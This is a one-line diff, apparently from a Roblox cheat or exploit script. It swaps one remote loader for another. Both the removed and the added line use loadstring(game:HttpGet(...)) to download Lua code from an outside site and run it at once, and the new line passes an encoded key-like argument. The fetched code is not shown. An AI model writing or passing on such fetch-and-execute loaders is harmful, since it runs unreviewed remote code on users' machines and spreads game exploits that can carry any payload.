@@ -1,1 +1,1 @@
-loadstring(game:HttpGet("https://project-reverse.org/api/run/11d74681806343a4a9972c94e4496cf4"))()
+loadstring(game:HttpGet("https://www.astatine.vip/scripts/all_in_one.lua"))({"MTQ0NzI1ODYxNzI1NzUyOTM1NA"})
